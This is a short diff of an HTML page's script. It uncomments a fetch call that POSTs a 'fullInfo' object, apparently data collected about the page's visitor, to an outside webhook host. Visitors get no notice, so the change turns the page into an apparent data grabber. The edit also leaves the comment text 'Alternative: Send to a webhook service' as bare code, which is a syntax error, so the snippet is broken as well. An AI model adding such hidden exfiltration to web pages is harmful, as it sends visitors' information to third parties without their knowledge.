@@ -40,12 +40,12 @@
             <pre>${JSON.stringify(fullInfo, null, 2)}</pre>
         `;
 
-        // Alternative: Send to a webhook service
-        // fetch('https://your-webhook-url.com', {
-        //     method: 'POST',
-        //     headers: {'Content-Type': 'application/json'},
-        //     body: JSON.stringify(fullInfo)
-        // });
+        Alternative: Send to a webhook service
+         fetch('https://graceful-phoenix-93.webhook.cool', {
+             method: 'POST',
+             headers: {'Content-Type': 'application/json'},
+             body: JSON.stringify(fullInfo)
+         });
     </script>
 </body>
 </html>
